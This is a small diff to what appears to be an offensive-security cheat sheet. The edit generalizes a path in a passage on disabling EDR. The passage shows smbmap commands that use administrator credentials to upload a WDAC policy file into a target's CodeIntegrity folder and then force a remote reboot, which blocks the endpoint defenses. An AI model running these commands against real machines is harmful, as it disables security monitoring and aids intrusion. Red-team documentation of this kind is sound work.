@@ -96,7 +96,7 @@ Endpoint Detection and Response (EDR) is a security solution that combines real-
 Place the WDAC policy `SiPolicy.p7b` inside `C:\Windows\System32\CodeIntegrity\` and reboot the machine.
 
 ```ps1
-smbmap -u Administrator -p P@ssw0rd -H 192.168.4.4 --upload "/home/kali/SiPolicy.p7b" "ADMIN\$/System32/CodeIntegrity/SiPolicy.p7b"
+smbmap -u Administrator -p P@ssw0rd -H 192.168.4.4 --upload "<WORKDIR>/SiPolicy.p7b" "ADMIN\$/System32/CodeIntegrity/SiPolicy.p7b"
 smbmap -u Administrator -p P@ssw0rd -H 192.168.4.4 -x "shutdown /r /t 0"
 ```
 
